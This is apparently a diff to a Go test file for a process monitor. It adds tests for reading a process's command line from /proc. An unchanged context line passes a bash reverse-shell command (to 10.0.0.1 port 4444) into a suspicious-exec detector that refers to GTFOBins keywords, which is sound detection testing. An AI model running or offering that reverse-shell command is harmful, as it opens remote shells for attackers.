@@ -2,8 +2,10 @@ package monitor
 
 import (
 	"os"
+	"os/exec"
 	"path/filepath"
 	"testing"
+	"time"
 )
 
 // helper: run matchSuspiciousExec against the compiled-in default patterns.
@@ -327,5 +329,39 @@ func TestMatchSuspiciousExec_RefinesGTFOBinsKeywords(t *testing.T) {
 	}
 	if p := matchSuspiciousExec("bash -c 'sh -i >& /dev/tcp/10.0.0.1/4444 0>&1'", gtfo); p != "bash-reverse-shell" {
 		t.Errorf("real redirect: got %q, want bash-reverse-shell", p)
+	}
+}
+
+// procReadCmdline joins the argv words of /proc/<pid>/cmdline with single
+// spaces; a last word ending in spaces is reported trimmed.
+func TestProcReadCmdline_JoinsArgvWords(t *testing.T) {
+	cmd := exec.Command("sh", "-c", "sleep 30", "x ")
+	if err := cmd.Start(); err != nil {
+		t.Skipf("cannot start a process: %v", err)
+	}
+	t.Cleanup(func() {
+		_ = cmd.Process.Kill()
+		_, _ = cmd.Process.Wait()
+	})
+	// A child just started can still be inside execve, where
+	// /proc/<pid>/cmdline reads empty; poll until argv appears.
+	var got string
+	deadline := time.Now().Add(5 * time.Second)
+	for {
+		got = procReadCmdline(cmd.Process.Pid)
+		if got != "" || time.Now().After(deadline) {
+			break
+		}
+		time.Sleep(10 * time.Millisecond)
+	}
+	if want := "sh -c sleep 30 x"; got != want {
+		t.Errorf("procReadCmdline = %q, want %q", got, want)
+	}
+}
+
+// An unreadable cmdline (exited process) reads as "".
+func TestProcReadCmdline_Unreadable(t *testing.T) {
+	if got := procReadCmdline(0); got != "" {
+		t.Errorf("procReadCmdline(0) = %q, want empty", got)
 	}
 }
